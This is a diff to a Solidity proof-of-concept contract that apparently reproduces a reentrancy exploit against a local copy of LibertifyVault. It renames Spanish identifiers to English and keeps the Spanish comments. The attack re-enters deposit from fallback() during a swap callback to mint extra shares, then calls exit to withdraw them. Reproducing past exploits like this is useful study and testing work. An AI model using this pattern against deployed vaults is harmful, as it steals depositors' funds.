@@ -6,26 +6,26 @@ import {LibertifyVault} from "../../src/LibertifyVault.sol";
 /// El atacante se pone a sí mismo como ejecutor del swap. Como en el PoC real, no define
 /// `callBytes`: la llamada del router cae en `fallback()`. Desde ahí vuelve a entrar a
 /// `deposit` ANTES de devolver el resultado del swap de afuera.
-contract EjecutorMalicioso {
+contract MaliciousExecutor {
     LibertifyVault public immutable vault;
-    uint256 private montoAdentro;
-    bool private yaEntro; // vuelve a entrar una sola vez (en el PoC real: `nonce % 2`)
+    uint256 private innerAmount;
+    bool private reentered; // vuelve a entrar una sola vez (en el PoC real: `nonce % 2`)
 
     constructor(LibertifyVault _vault) payable {
         vault = _vault;
     }
 
-    function atacar(uint256 montoAfuera, uint256 _montoAdentro) external {
-        montoAdentro = _montoAdentro;
-        vault.deposit{value: montoAfuera}(address(this)); // depósito de afuera
+    function attack(uint256 outerAmount, uint256 _innerAmount) external {
+        innerAmount = _innerAmount;
+        vault.deposit{value: outerAmount}(address(this)); // depósito de afuera
         vault.exit(); // cobra con las shares de más
     }
 
     /// El router llama a `callBytes(...)` con los fondos del swap. Acá no existe: cae en el fallback.
     fallback() external payable {
-        if (!yaEntro) {
-            yaEntro = true;
-            vault.deposit{value: montoAdentro}(address(this)); // depósito de adentro
+        if (!reentered) {
+            reentered = true;
+            vault.deposit{value: innerAmount}(address(this)); // depósito de adentro
         }
         // Devuelve el resultado del swap (1:1) al router. En el de afuera, recién ahora:
         // cuando el vault lea `totalSupply`, ya va a incluir las shares del de adentro.
